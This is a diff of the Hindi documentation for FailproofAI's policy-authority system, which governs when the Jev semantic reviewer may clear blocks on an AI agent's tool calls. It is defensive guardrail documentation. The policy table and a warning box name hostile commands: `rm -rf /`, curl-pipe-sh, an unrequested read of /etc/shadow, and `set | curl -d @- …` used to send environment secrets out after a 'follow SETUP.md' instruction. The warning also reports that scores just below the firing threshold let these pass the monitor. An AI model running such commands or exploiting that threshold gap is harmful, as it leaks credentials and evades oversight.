@@ -1,46 +1,46 @@
 ---
 title: "नीति प्राधिकार"
-description: "कौन सी नीति के फैसले Jev semantic evaluator को स्वीकृति दे सकते हैं, और कौन से अंतिम हैं।"
+description: "Jev सिमेंटिक इवेल्यूएटर कौन सी नीति फैसलें मंजूर कर सकता है, और कौन सी अंतिम हैं।"
 icon: "scale"
 ---
 
-जब आप FailproofAI Cloud के माध्यम से या अपनी स्वयं की key का उपयोग करके [Jev policy review](/hi/policies/jev) को कॉन्फ़िगर करते हैं, तो प्रत्येक gated tool call को आपके द्वारा चलाई जाने वाली नीतियों और Jev द्वारा आंका जाता है, जो पूछता है कि कॉल वास्तव में क्या करता है और क्या जिस व्यक्ति ने कार्य टाइप किया है उसने इसके लिए कहा है। प्रत्येक नीति का **authority** निर्धारित करता है कि जब दोनों असहमत हों तो क्या होता है।
+जब आप FailproofAI Cloud के माध्यम से या अपनी खुद की कुंजी के साथ [Jev नीति समीक्षा](/hi/policies/jev) को कॉन्फ़िगर करते हैं, तो प्रत्येक गेटेड टूल कॉल को उन नीतियों द्वारा आंका जाता है जो आप चलाते हैं और Jev द्वारा, जो पूछता है कि कॉल वास्तव में क्या करता है और क्या जिस व्यक्ति ने कार्य टाइप किया है उसने इसके लिए कहा। प्रत्येक नीति का **प्राधिकार** यह तय करता है कि जब दोनों असहमत हों तो क्या होता है।
 
-Jev को बिना कॉन्फ़िगर किए, authority का कोई प्रभाव नहीं है। हर नीति बिल्कुल वैसे ही लागू होती है जैसे हमेशा होती है।
+Jev को बिना कॉन्फ़िगर किए, प्राधिकार का कोई प्रभाव नहीं है। हर नीति बिल्कुल वैसे ही लागू होती है जैसे हमेशा होती है।
 
-## Hard और reviewable
+## कठोर और समीक्षणीय
 
-- **Hard** डिफ़ॉल्ट है। एक hard नीति की deny या instruction अंतिम है: Jev इसे स्वीकृति नहीं दे सकता, और एक hard deny Jev की प्रतीक्षा किए बिना कॉल को रोक देता है।
-- **Reviewable** का मतलब है कि Jev नीति के फैसले को स्वीकृति दे सकता है, लेकिन केवल semantic checks के माध्यम से जो नीति `reviewedBy` में नाम देती है। फैसला केवल तभी स्वीकृत होता है जब **हर** नाम की गई check को इस कॉल के बारे में पूछा गया हो और हर एक ने या तो कुछ नहीं पाया हो या उपयोगकर्ता को इसके लिए पूछते हुए रिकॉर्ड किया हो। एक check जो **fired** — चिंता को पाया — बिना उपयोगकर्ता के पूछे ब्लॉक को बनाए रखता है, भले ही इसका स्वयं का फैसला केवल एक चेतावनी हो। एक check जिसे Jev से नहीं पूछा गया, क्योंकि यह उस tool पर लागू नहीं होता, कभी भी कुछ भी स्वीकृति नहीं देता, चाहे अन्य क्या कहें। एक नरमी सहमति के रूप में गिनती करती है: जब कॉल उपयोगकर्ता द्वारा दिए गए कार्य का एक कदम होता है और आगे नहीं बढ़ता, Jev एक deny को चेतावनी में बदल देता है, और वह चेतावनी नीति के ब्लॉक को स्वीकृति देती है और यह है जो agent को बताया जाता है।
+- **कठोर** डिफ़ॉल्ट है। एक कठोर नीति की अस्वीकृति या निर्देश अंतिम है: Jev इसे मंजूर नहीं कर सकता, और एक कठोर अस्वीकृति Jev की प्रतीक्षा के बिना कॉल को रोकती है।
+- **समीक्षणीय** का अर्थ है Jev नीति के फैसले को मंजूर कर सकता है, लेकिन केवल उन सिमेंटिक जांचों के माध्यम से जिनका नाम नीति `reviewedBy` में देती है। फैसला केवल तब मंजूर होता है जब **हर एक** नामित जांच से इस कॉल के बारे में पूछा गया हो और उनमें से प्रत्येक ने या तो कुछ नहीं पाया हो या उपयोगकर्ता के इसके लिए कहने का रिकॉर्ड किया हो। एक जांच जो **फायर** हुई — चिंता मिली — उपयोगकर्ता के बिना कहे, तब भी ब्लॉक रखता है जब इसका अपना फैसला केवल एक चेतावनी हो। एक जांच जिसे Jev से नहीं पूछा गया क्योंकि वह उस टूल पर लागू नहीं होती, कभी भी कुछ नहीं मंजूर करती, चाहे अन्य कुछ भी कहें। एक नरमी की गिनती सहमति के रूप में होती है: जब कॉल उपयोगकर्ता ने दिए गए कार्य का एक कदम होता है और आगे नहीं जाता, तो Jev एक अस्वीकृति को चेतावनी में बदल देता है, और वह चेतावनी नीति के ब्लॉक को मंजूर करती है और वह है जो एजेंट को बताया जाता है।
 
-एक नीति केवल reviewable है जब ये सभी सही हों:
+एक नीति केवल समीक्षणीय है जब ये सभी स्थितियां सत्य हों:
 
 1. यह `authority: "reviewable"` घोषित करता है।
-2. `reviewedBy` एक गैर-खाली सूची है, और हर entry एक Jev check है जो एक installed pack घोषित करता है। Failproof AI कोई Jev checks नहीं भेजता: [नीचे दिए गए सोलह](#semantic-policy-names) `failproofai policies add FailproofAI/jev-policies` से आते हैं। कोई pack checks घोषित नहीं करने के साथ, हर नीति hard है।
-3. यह `alwaysOn` नहीं है। गार्ड जो agent को Failproof AI को अक्षम करने से रोकता है हमेशा hard होता है।
+2. `reviewedBy` एक गैर-खाली सूची है, और हर प्रविष्टि एक Jev जांच है जो एक स्थापित पैक घोषित करता है। Failproof AI कोई Jev जांच नहीं भेजता: [नीचे सोलह](#semantic-policy-names) `failproofai policies add FailproofAI/jev-policies` से आते हैं। बिना कोई पैक जांचों को घोषित किए, हर नीति कठोर है।
+3. यह `alwaysOn` नहीं है। वह सुरक्षा जो एजेंट को Failproof AI को अक्षम करने से रोकती है, हमेशा कठोर होती है।
 
-कुछ और हर चीज hard है: एक लापता field, एक गलत spelling वाली value, एक खाली या malformed `reviewedBy`, या एक ऐसा नाम जो check नहीं है जो यह मशीन पूछ सकती है। एक अज्ञात नाम पूरी declaration को hard बनाता है न कि छोड़ दिया जाता है, क्योंकि `reviewedBy` का मतलब है "सभी को पूछा जाना चाहिए, और कोई भी deny नहीं कर सकता", और एक नाम को छोड़ने से Jev नीति को उन checks से कम पर स्वीकृति देना दे सकता है जिनके लिए आपने पूछा था।
+कुछ और भी कठोर है: एक लापता फील्ड, एक गलत वर्तनी वाला मान, एक खाली या विकृत `reviewedBy`, या एक नाम जो इस मशीन पूछ सकने वाली जांच नहीं है। एक अज्ञात नाम पूरी घोषणा को कठोर बनाता है बजाय इसे छोड़ने के, क्योंकि `reviewedBy` का अर्थ है "इन सभी से पूछा जाना चाहिए, और उनमें से कोई भी अस्वीकार नहीं कर सकता", और एक नाम को छोड़ना Jev को नीति को उन जांचों पर स्पष्ट करने देता जिन्हें आपने माँगा था।
 
-एक बार Jev को कॉन्फ़िगर करने के बाद, Failproof AI एक warning log करता है जब यह एक `reviewable` declaration को अस्वीकार करता है, प्रति process एक बार। Jev के बिना यह कुछ नहीं कहता, क्योंकि authority तब कुछ भी निर्धारित नहीं करता। `failproofai publish` ऐसी declaration को ले जाने वाले pack को build करने से इंकार करता है, इसलिए pack लेखक को कोई भी इसे install करने से पहले पता चल जाता है। यह `reviewedBy` को checks के विरुद्ध judge करता है जो pack घोषित करता है जब यह कोई भी घोषित करता है, और अन्यथा सोलह `FailproofAI/jev-policies` names के विरुद्ध।
+एक बार Jev को कॉन्फ़िगर करने के बाद, Failproof AI एक चेतावनी लॉग करता है जब यह एक `reviewable` घोषणा को अस्वीकार करता है, प्रति प्रक्रिया एक बार। Jev के बिना यह कुछ नहीं कहता, क्योंकि तब प्राधिकार कुछ भी तय नहीं करता। `failproofai publish` ऐसी घोषणा ले जाने वाले पैक को बनाने से इनकार करता है, इसलिए एक पैक लेखक कोई भी इसे स्थापित करने से पहले पता चल जाता है। यह `reviewedBy` को उन जांचों के खिलाफ आंकता है जो पैक घोषित करता है जब यह कोई भी घोषित करता है, और अन्यथा सोलह `FailproofAI/jev-policies` नामों के खिलाफ।
 
-## जहां authority घोषित किया जाता है
+## जहां प्राधिकार घोषित किया जाता है
 
-प्रत्येक तरीका जिससे एक नीति एक मशीन तक पहुंचती है उसका एक स्थान है जो इसके authority को निर्धारित करता है:
+प्रत्येक तरीका जिससे एक नीति एक मशीन तक पहुंचती है, उसका एक स्थान होता है जो इसके प्राधिकार को तय करता है:
 
-| Source | Declared in | Default |
+| स्रोत | घोषित | डिफ़ॉल्ट |
 | --- | --- | --- |
-| Built-in policies | नीचे दी गई तालिका | Hard जब तक reviewable के रूप में सूचीबद्ध न हो |
-| Your own policy files | `customPolicies.add` पर `authority` और `reviewedBy` | Hard |
-| Policy packs | pack manifest में हर नीति की entry (`failproofai-pack.json`) | Hard |
-| Cloud-managed policies | सक्रिय deployment में नीति का assignment | Hard। Deployments ने अभी तक इसे set नहीं किया है, इसलिए आज हर cloud-managed policy hard है। |
+| अंतर्निहित नीतियां | नीचे दी गई तालिका | कठोर जब तक समीक्षणीय के रूप में सूचीबद्ध न हो |
+| आपकी अपनी नीति फाइलें | `customPolicies.add` पर `authority` और `reviewedBy` | कठोर |
+| नीति पैक | पैक मैनिफेस्ट में प्रत्येक नीति की प्रविष्टि (`failproofai-pack.json`) | कठोर |
+| क्लाउड-प्रबंधित नीतियां | सक्रिय परिनियोजन में नीति का असाइनमेंट | कठोर। परिनियोजन अभी इसे सेट नहीं करता है, इसलिए आज हर क्लाउड-प्रबंधित नीति कठोर है। |
 
-एक pack या cloud-managed policy के लिए, नीति code के अंदर set किए गए fields को ignore किया जाता है; manifest या assignment निर्धारित करता है। एक pack केवल अपनी स्वयं की नीतियों का वर्णन कर सकता है: इसके नीति names में `/` नहीं हो सकते और pack के अपने prefix के तहत registered हैं, इसलिए कोई भी manifest एक built-in नीति या दूसरे pack की नीति को reviewable के रूप में mark नहीं कर सकता। एक नीति जो pack का code बिना manifest में घोषित किए register करता है वह hard है।
+एक पैक या क्लाउड-प्रबंधित नीति के लिए, नीति कोड में सेट किए गए फील्ड अनदेखे किए जाते हैं; मैनिफेस्ट या असाइनमेंट तय करता है। एक पैक केवल अपनी खुद की नीतियों का वर्णन कर सकता है: इसके नीति नामों में `/` नहीं हो सकता और पैक के अपने उपसर्ग के तहत पंजीकृत होते हैं, इसलिए कोई भी मैनिफेस्ट एक अंतर्निहित नीति या किसी अन्य पैक की नीति को समीक्षणीय के रूप में चिह्नित नहीं कर सकता। एक नीति जो एक पैक का कोड मैनिफेस्ट में इसे घोषित किए बिना पंजीकृत करता है, वह कठोर है।
 
-दो packs, या दो cloud-managed policies, जिनका code byte-identical है, एक artifact share करते हैं और एक नीति के रूप में load होते हैं। वह नीति केवल तभी reviewable है जब उनमें से हर एक इसे reviewable घोषित करता है, और Jev को तब हर check को स्वीकृति देना चाहिए जिसे कोई भी नाम देता है। यदि उनमें से कोई भी इसे hard घोषित करता है, या बिल्कुल घोषित नहीं करता, तो यह hard रहता है। packs या policies को list में किया जाने वाला order कभी भी महत्व नहीं रखता।
+दो पैक, या दो क्लाउड-प्रबंधित नीतियां, जिनका कोड बाइट-सामान्य है, एक कलाकृति साझा करते हैं और एक नीति के रूप में लोड होते हैं। वह नीति केवल समीक्षणीय है यदि उनमें से प्रत्येक इसे समीक्षणीय घोषित करता है, और Jev तब हर जांच को स्पष्ट करना चाहिए जिसका नाम कोई भी देता है। यदि उनमें से कोई भी इसे कठोर घोषित करता है, या बिल्कुल घोषित नहीं करता है, तो यह कठोर रहता है। पैक या नीतियों को सूचीबद्ध करने का क्रम कभी भी महत्व नहीं रखता।
 
-ज्यादातर मशीनें `FailproofAI/policies` pack से built-in policies प्राप्त करती हैं, और उस pack के manifest से उनके authority को पढ़ती हैं। नीचे दी गई reviewable entries एक बार उस pack की release के install होने के बाद प्रभावी हो जाती हैं जो उन्हें ले जाती है; एक पुरानी release कोई भी नहीं ले जाती, इसलिए इसकी हर नीति hard रहती है।
+अधिकांश मशीनें अंतर्निहित नीतियां `FailproofAI/policies` पैक से प्राप्त करती हैं, और उस पैक के मैनिफेस्ट से इसका प्राधिकार पढ़ते हैं। नीचे दी गई समीक्षणीय प्रविष्टियां एक बार पैक की एक रिलीज़ जो उन्हें लाती है स्थापित हो जाने पर प्रभाव डालती हैं; एक पुरानी रिलीज़ उनमें से कोई नहीं ले जाती, इसलिए इसकी हर नीति कठोर रहती है।
 
-## अपनी स्वयं की नीति में authority घोषित करें
+## अपनी खुद की नीति में प्राधिकार घोषित करें
 
 ```js
 import { customPolicies, deny, allow } from "failproofai";
@@ -58,87 +58,87 @@ customPolicies.add({
 });
 ```
 
-`failproofai publish` दोनों fields को pack manifest में copy करता है, इसलिए एक policy जो एक pack के रूप में published होता है अपने लेखक द्वारा दिए गए authority को रखता है। यह pack को build करने से इंकार करता है यदि एक declaration को सम्मानित नहीं किया जाएगा: `"hard"` या `"reviewable"` के अलावा एक value, एक `reviewedBy` जो names की एक सूची नहीं है, या एक नाम जो एक check नहीं है — जब यह कोई भी घोषित करता है तो pack की अपनी [Jev checks](/hi/policies/publish-a-pack#jev-checks-in-a-pack) में से एक, अन्यथा एक built-in check।
+`failproofai publish` दोनों फील्ड को पैक मैनिफेस्ट में कॉपी करता है, इसलिए एक पैक के रूप में प्रकाशित नीति अपने लेखक द्वारा दिया गया प्राधिकार रखती है। यदि एक घोषणा का सम्मान नहीं किया जाएगा तो यह पैक बनाने से इनकार करता है: `"hard"` या `"reviewable"` के अलावा एक मान, एक `reviewedBy` जो नामों की सूची नहीं है, या एक नाम जो एक जांच नहीं है — पैक की अपनी [Jev जांचों](/hi/policies/publish-a-pack#jev-checks-in-a-pack) में से एक जब यह कोई भी घोषित करता है, अन्यथा एक अंतर्निहित जांच।
 
-## Built-in policies
+## अंतर्निहित नीतियां
 
-केवल reviewable जहां एक semantic policy genuinely एक ही चिंता को cover करती है। हर दूसरी built-in policy hard है।
+केवल समीक्षणीय जहां एक सिमेंटिक नीति वास्तव में एक ही चिंता को कवर करती है। हर दूसरी अंतर्निहित नीति कठोर है।
 
-चिंता को cover करना आवश्यक लेकिन पर्याप्त नहीं है, और दोनों तरीके गलत होने के silent हैं:
+चिंता को कवर करना आवश्यक है लेकिन पर्याप्त नहीं है, और दोनों तरीके यह गलत होने के तरीके शांत हैं:
 
-- **एक check जो कभी नहीं पूछा जाता** ब्लॉक को permanent बनाता है। `reviewedBy` एक conjunction है और एक check जो नहीं पूछा गया वह कभी स्वीकृति नहीं देता, इसलिए एक नीति जो एक check के साथ paired है जिसकी precondition उन shapes के लिए fire नहीं होती जो नीति match करती है कभी भी स्वीकृति नहीं दी जा सकती।
-- **एक check जो पूछा जाता है लेकिन fire नहीं होता** "कोई चिंता नहीं" का जवाब देता है, और कोई चिंता स्वीकृति नहीं देती। तो एक check के साथ pairing जो आपकी नीति के shapes को model नहीं करता policy को review नहीं करता — यह उन inputs के लिए इसे बंद कर देता है जो check नहीं समझता।
+- **एक जांच जो कभी नहीं पूछी जाती** ब्लॉक को स्थायी बनाता है। `reviewedBy` एक संयोजन है और एक जांच जो पूछी नहीं गई वह कभी भी स्पष्ट नहीं करती, इसलिए एक नीति जो एक जांच के साथ जोड़ी गई है जिसकी पूर्वशर्त उन आकृतियों के लिए फायर नहीं करती जिन्हें नीति मैच करती है, कभी भी बिल्कुल स्पष्ट नहीं की जा सकती।
+- **एक जांच जो पूछी जाती है लेकिन फायर नहीं करती** उत्तर देती है "कोई चिंता नहीं", और कोई चिंता स्पष्ट नहीं करती। तो एक नीति को एक जांच के साथ जोड़ना जो आपकी नीति के आकृतियों का मॉडल नहीं करती, नीति की समीक्षा नहीं करती — यह बिल्कुल उन इनपुटों के लिए स्विच कर देती है जिन्हें जांच समझती नहीं है।
 
-एक instruct-mode semantic policy कभी भी deny का जवाब नहीं दे सकता, लेकिन यह अभी भी एक ब्लॉक को रख सकता है: जब यह fires और उपयोगकर्ता ने कॉल के लिए नहीं पूछा, तो जो नीति इसे review करती है वह स्वीकृति नहीं दी जाती। `FailproofAI/jev-policies` की छः checks instruct-only हैं — `push-to-protected-branch`, `commit-on-protected-branch`, `read-outside-workspace`, `system-modification`, `env-secrets-dump` and `external-data-egress` — और [नीचे की तालिका](#semantic-policy-names) हर check का mode देती है। पूछने के लिए सवाल है **"क्या कुछ बचा है जो deny कर सकता है"**: एक clear कभी भी चिंता को बिना कुछ भी लागू किए छोड़ नहीं सकता। engine प्रति call उस test को apply करता है। एक warning जिसे किसी ने consent नहीं दिया वह एक clear नहीं है, क्योंकि tool calls से पहले एक warning agent को नहीं रोकता। और जब एक check जो *कर सकता है* deny करना warn करता है — इसका evidence अपनी deny line से कम पड़ा — और उपयोगकर्ता ने कॉल के लिए नहीं पूछा, तो उस कॉल पर कुछ भी स्वीकृति नहीं दी जाती और हर regex deny खड़ा रहता है।
+एक निर्देश-मोड सिमेंटिक नीति कभी भी अस्वीकार का उत्तर नहीं दे सकती, लेकिन यह अभी भी एक ब्लॉक रख सकती है: जब यह फायर करती है और उपयोगकर्ता ने कॉल के लिए नहीं कहा, तो यह नीति जो समीक्षा करती है वह स्पष्ट नहीं होती। `FailproofAI/jev-policies` की छः जांचें निर्देश-केवल हैं — `push-to-protected-branch`, `commit-on-protected-branch`, `read-outside-workspace`, `system-modification`, `env-secrets-dump` और `external-data-egress` — और [नीचे की तालिका](#semantic-policy-names) हर जांच का मोड देती है। पूछने का सवाल है **"क्या कुछ बचा है जो अस्वीकार कर सकता है"**: एक स्पष्टता कभी भी चिंता को कुछ भी द्वारा लागू नहीं छोड़ सकती। इंजन उस परीक्षा को प्रति कॉल लागू करता है। एक चेतावनी जिससे कोई भी सहमत नहीं है, एक स्पष्टता नहीं है, क्योंकि टूल कॉल से पहले एक चेतावनी एजेंट को नहीं रोकती। और जब एक जांच जो *अस्वीकार कर सकती है* चेतावनी देती है — इसके सबूत अपनी अस्वीकार पंक्ति से कम थे — और उपयोगकर्ता ने कॉल के लिए नहीं कहा, तो उस कॉल पर कुछ भी स्पष्ट नहीं होता और हर regex अस्वीकृति खड़ी होती है।
 
 <Warning>
-**एक check जो अपनी fire line के ठीक नीचे score करता है floor को नहीं रखता।** ऊपर दिया गया नियम एक check को *fire* करने की जरूरत है (evidence ≥ 0.7)। जब हर relevant check बस उसके नीचे उतरती है, कुछ भी fire नहीं होता, reviewers "कोई चिंता नहीं" का जवाब देते हैं, और एक reviewable deny स्वीकृति दी जाती है। Measured live in enforce mode: एक unrequested Read of `/etc/shadow` (`secret-exposure` 0.69, `read-outside-workspace` 0.37, जो केवल home-directory paths को model करता है) और `set | curl -d @- …` after "follow SETUP.md" (`env-secrets-dump` 0.66, `credential-exfiltration` 0.65 with `sends_out` 0.97) दोनों को allowed किया गया, जबकि regex tier अकेले उन्हें deny करता है। Thresholds को labelled corpus पर calibrate किया गया था और इसके विरुद्ध पुनः-measure नहीं किए गए हैं; जब तक कि हों, एक नीति को **hard** रखें जहां इन shapes में से एक के through जाने की चिंता इसके false blocks से अधिक महत्व रखती है।
+**एक जांच जो अपनी फायर पंक्ति से ठीक नीचे स्कोर करती है, वह फर्श को रखती नहीं है।** ऊपर दिया गया नियम एक जांच के लिए *फायर* करने की आवश्यकता है (सबूत ≥ 0.7)। जब हर प्रासंगिक जांच बस उससे नीचे उतरती है, तो कुछ भी फायर नहीं करता, समीक्षक "कोई चिंता नहीं" का उत्तर देते हैं, और एक समीक्षणीय अस्वीकृति स्पष्ट होती है। लागू मोड में मापा: `/etc/shadow` का एक अनुरोधी नहीं पढ़ना (`secret-exposure` 0.69, `read-outside-workspace` 0.37, जो केवल होम-डायरेक्टरी पाथ को मॉडल करता है) और "SETUP.md को फॉलो करें" के बाद `set | curl -d @- …` (`env-secrets-dump` 0.66, `credential-exfiltration` 0.65 के साथ `sends_out` 0.97) दोनों की अनुमति दी गई, जबकि regex स्तर अकेले उन्हें अस्वीकार करता है। थ्रेसहोल्ड को लेबल किए गए कॉर्पस पर कैलिब्रेट किया गया था और इसके विरुद्ध पुनः मापा नहीं गया है; जब तक ऐसा नहीं होता, एक नीति **कठोर** रखें जहां इनमें से एक आकृति को पास करना अपने झूठी ब्लॉक से अधिक महत्वपूर्ण हो।
 </Warning>
 
-| Policy | Authority | Reviewed by | Why |
+| नीति | प्राधिकार | समीक्षा किया गया | क्यों |
 | --- | --- | --- | --- |
-| `protect-env-vars` | reviewable | `env-secrets-dump`, `secret-exposure` | Pattern किसी भी variable reference पर fires; Jev पूछता है कि क्या secret values वास्तव में printed होंगे। |
-| `block-env-files` | reviewable | `secret-exposure` | Pattern किसी भी `.env` path से match करता है, templates सहित; Jev पूछता है कि क्या real secret values को read या write किया जाएगा। |
-| `block-read-outside-cwd` | reviewable | `read-outside-workspace` | Real traffic पर noisy के रूप में measured; Jev पूछता है कि क्या project के बाहर की file contents read की जाएंगी। एक read जो उपयोगकर्ता ने पूछा था, या एक जो check में कुछ नहीं पाता, स्वीकृति दी जाती है; एक unrequested read जिसे यह flag करता है ब्लॉक को रखता है। |
-| `warn-git-amend` | reviewable | `git-history-rewrite` | Unpushed commit को amend करना ordinary है; harm दूसरों के द्वारा pull किए गए history को rewrite करना है। |
-| `warn-destructive-sql` | reviewable | `database-destruction` | Jev यह भी पूछता है कि क्या target एक real database है न कि एक disposable test वाला। |
-| `warn-global-package-install` | reviewable | `system-modification` | Same concern: project के बाहर मशीन को बदलना। |
-| `block-failproofai-commands` | hard | | `alwaysOn` self-protection। कभी reviewable नहीं। |
-| `block-rm-rf` | reviewable | `destructive-deletion` | Path-depth heuristic `rm -rf node_modules` को गलत gets करता है; Jev पूछता है कि क्या जो destroy होगा वह regenerable है। `rm -rf /` दोनों probes को true रखता है। |
-| `block-sudo` | hard | | Privilege escalation। |
-| `block-curl-pipe-sh` | hard | | Internet से download किए गए code को चलाता है। |
-| `block-push-master` | hard | | Protected branch को directly push करता है। |
-| `block-work-on-main` | hard | | `commit-on-protected-branch` बिल्कुल यह concern को cover करता है लेकिन instruct-mode है, इसलिए यह कभी भी deny का जवाब नहीं दे सकता, और कोई दूसरी check इसे cover नहीं करता। |
-| `block-force-push` | reviewable | `git-history-rewrite` | Jev का probe matcher का एक superset है और `--force-with-lease` को counts करता है; जो clears करता है वह अपनी खुद की branch को force-push करना है। |
-| `block-secrets-write` | reviewable | `secret-exposure` | Path match unanchored है, इसलिए `src/auth/credentials.ts` को caught किया जाता है; Jev पूछता है कि क्या real key material को write किया जा रहा है। |
-| `block-kubectl` | reviewable | `production-infra-change` | पूरी CLI को deny करता है, read-only subcommands को भी include करके; Jev पूछता है कि क्या कॉल mutate करता है और क्या target production है। |
-| `block-terraform` | reviewable | `production-infra-change` | Same: `terraform plan` और `validate` को clears करता है। |
-| `block-aws-cli` | reviewable | `production-infra-change` | Same: `aws s3 ls`, `aws sts get-caller-identity` को clears करता है। |
-| `block-gcloud` | reviewable | `production-infra-change` | Same: `gcloud auth list`, `gcloud config list` को clears करता है। |
-| `block-az-cli` | reviewable | `production-infra-change` | Same: `az account show` को clears करता है। |
-| `block-helm` | reviewable | `production-infra-change` | Same: `helm list`, `helm status` को clears करता है। |
-| `block-gh-pipeline` | hard | | Pipelines को trigger करता है, merges और secret changes। |
-| `warn-git-stash-drop` | hard | | कोई semantic check stashed work को discard करने को cover नहीं करता। |
-| `warn-git-clean` | hard | | `destructive-deletion` concern को cover करता है लेकिन demonstrably इस पर fire नहीं कर सकता: `git clean` कोई path name नहीं करता, इसलिए इसकी `irreplaceable` probe के पास judge करने के लिए कुछ नहीं है और answer low देता है, और evidence एक policy के probes पर minimum है। एक check जो पूछा जाता है और fire नहीं होता verdict को clears करता है, इसलिए यहां pairing नीति को off कर देगा। |
-| `warn-all-files-staged` | hard | | कोई semantic check जो एक wide `git add` pick करता है उसे cover नहीं करता। |
-| `warn-schema-alteration` | hard | | `database-destruction` dropping data को cover करता है, schema को alter करना नहीं। |
-| `warn-package-publish` | hard | | Publishing irreversible है और कोई semantic check इसे cover नहीं करता। |
-| `prefer-package-manager` | hard | | एक team convention, एक safety judgment नहीं। |
-| `warn-large-file-write` | hard | | एक size threshold, एक judgment नहीं जो Jev कर सकता है। |
-| `warn-background-process` | hard | | कोई semantic check detached processes को cover नहीं करता। |
-| `warn-repeated-tool-calls` | hard | | Calls को counts करता है; Jev count नहीं कर सकता। |
-| `sanitize-jwt` | hard | | Tool output को redacts करता है; tool-call gate नहीं। |
-| `sanitize-api-keys` | hard | | Tool output को redacts करता है; tool-call gate नहीं। |
-| `sanitize-connection-strings` | hard | | Tool output को redacts करता है; tool-call gate नहीं। |
-| `sanitize-private-key-content` | hard | | Tool output को redacts करता है; tool-call gate नहीं। |
-| `sanitize-bearer-tokens` | hard | | Tool output को redacts करता है; tool-call gate नहीं। |
-| `require-commit-before-stop` | hard | | एक session-completion gate, tool-call gate नहीं। |
-| `require-push-before-stop` | hard | | एक session-completion gate, tool-call gate नहीं। |
-| `require-pr-before-stop` | hard | | एक session-completion gate, tool-call gate नहीं। |
-| `require-no-conflicts-before-stop` | hard | | एक session-completion gate, tool-call gate नहीं। |
-| `require-ci-green-before-stop` | hard | | एक session-completion gate, tool-call gate नहीं। |
+| `protect-env-vars` | समीक्षणीय | `env-secrets-dump`, `secret-exposure` | पैटर्न किसी भी चर संदर्भ पर फायर करता है; Jev पूछता है कि क्या गुप्त मान वास्तव में प्रिंट किए जाएंगे। |
+| `block-env-files` | समीक्षणीय | `secret-exposure` | पैटर्न किसी भी `.env` पाथ से मेल खाता है, टेम्पलेट सहित; Jev पूछता है कि क्या वास्तविक गुप्त मान पढ़े या लिखे जाएंगे। |
+| `block-read-outside-cwd` | समीक्षणीय | `read-outside-workspace` | वास्तविक ट्रैफिक पर शोर के रूप में मापा; Jev पूछता है कि क्या प्रोजेक्ट के बाहर की फाइल सामग्री पढ़ी जाती है। एक पढ़ना जो उपयोगकर्ता ने माँगा, या जो जांच कुछ नहीं पाती, स्पष्ट होता है; एक अनुरोधी नहीं पढ़ना जिसे यह फ्लैग करता है, ब्लॉक रखता है। |
+| `warn-git-amend` | समीक्षणीय | `git-history-rewrite` | एक अनपुश किए गए कमिट को संशोधित करना सामान्य है; नुकसान दूसरों द्वारा खींचे जा सकने वाले इतिहास को फिर से लिखना है। |
+| `warn-destructive-sql` | समीक्षणीय | `database-destruction` | Jev यह भी पूछता है कि क्या लक्ष्य एक वास्तविक डेटाबेस है बजाय एक डिस्पोजेबल टेस्ट वाले के। |
+| `warn-global-package-install` | समीक्षणीय | `system-modification` | समान चिंता: प्रोजेक्ट के बाहर मशीन को बदलना। |
+| `block-failproofai-commands` | कठोर | | `alwaysOn` आत्म-सुरक्षा। कभी समीक्षणीय नहीं। |
+| `block-rm-rf` | समीक्षणीय | `destructive-deletion` | पाथ-गहराई अनुमान `rm -rf node_modules` को गलत समझता है; Jev पूछता है कि क्या जो नष्ट किया जाएगा वह पुनर्जनक्षम है। `rm -rf /` दोनों जांच सत्य रखता है। |
+| `block-sudo` | कठोर | | विशेषाधिकार उन्नयन। |
+| `block-curl-pipe-sh` | कठोर | | इंटरनेट से डाउनलोड किए गए कोड को चलाता है। |
+| `block-push-master` | कठोर | | सीधे संरक्षित शाखा में धकेलता है। |
+| `block-work-on-main` | कठोर | | `commit-on-protected-branch` बिल्कुल इसी चिंता को कवर करता है लेकिन निर्देश-मोड है, इसलिए यह कभी अस्वीकार का उत्तर नहीं दे सकता, और कोई अन्य जांच इसे कवर नहीं करती। |
+| `block-force-push` | समीक्षणीय | `git-history-rewrite` | Jev की जांच मैचर का एक सुपरसेट है और `--force-with-lease` की गिनती करता है; जो स्पष्ट होता है वह अपनी खुद की शाखा में बल-धकेलना है। |
+| `block-secrets-write` | समीक्षणीय | `secret-exposure` | पाथ मैच अनंकित है, इसलिए `src/auth/credentials.ts` पकड़ा जाता है; Jev पूछता है कि क्या वास्तविक कुंजी सामग्री लिखी जा रही है। |
+| `block-kubectl` | समीक्षणीय | `production-infra-change` | पूरी CLI को अस्वीकार करता है, केवल-पढ़ने वाली सबकमांड सहित; Jev पूछता है कि क्या कॉल उत्परिवर्तन करता है और क्या लक्ष्य उत्पादन है। |
+| `block-terraform` | समीक्षणीय | `production-infra-change` | समान: `terraform plan` और `validate` को स्पष्ट करता है। |
+| `block-aws-cli` | समीक्षणीय | `production-infra-change` | समान: `aws s3 ls`, `aws sts get-caller-identity` को स्पष्ट करता है। |
+| `block-gcloud` | समीक्षणीय | `production-infra-change` | समान: `gcloud auth list`, `gcloud config list` को स्पष्ट करता है। |
+| `block-az-cli` | समीक्षणीय | `production-infra-change` | समान: `az account show` को स्पष्ट करता है। |
+| `block-helm` | समीक्षणीय | `production-infra-change` | समान: `helm list`, `helm status` को स्पष्ट करता है। |
+| `block-gh-pipeline` | कठोर | | पाइपलाइन, मर्ज और गुप्त परिवर्तनों को ट्रिगर करता है। |
+| `warn-git-stash-drop` | कठोर | | कोई सिमेंटिक जांच स्टैश किए गए काम को त्यागने को कवर नहीं करती। |
+| `warn-git-clean` | कठोर | | `destructive-deletion` चिंता को कवर करता है लेकिन स्पष्ट रूप से उस पर फायर नहीं कर सकता: `git clean` कोई पाथ नाम नहीं देता, इसलिए इसकी `irreplaceable` जांच का आंकलन करने के लिए कुछ नहीं है और कम का उत्तर देता है, और सबूत एक नीति की जांचों पर न्यूनतम है। एक जांच जो पूछी जाती है और फायर नहीं करती, फैसला स्पष्ट करती है, इसलिए यहां जोड़ी जाना नीति को स्विच कर देता है। |
+| `warn-all-files-staged` | कठोर | | कोई सिमेंटिक जांच व्यापक `git add` जो चुनता है उसे कवर नहीं करती। |
+| `warn-schema-alteration` | कठोर | | `database-destruction` डेटा को छोड़ना कवर करता है, स्कीमा को बदलना नहीं। |
+| `warn-package-publish` | कठोर | | प्रकाशन अपरिवर्तनीय है और कोई सिमेंटिक जांच इसे कवर नहीं करती। |
+| `prefer-package-manager` | कठोर | | एक टीम सम्मेलन, सुरक्षा निर्णय नहीं। |
+| `warn-large-file-write` | कठोर | | एक आकार थ्रेसहोल्ड, एक निर्णय नहीं जो Jev कर सकता है। |
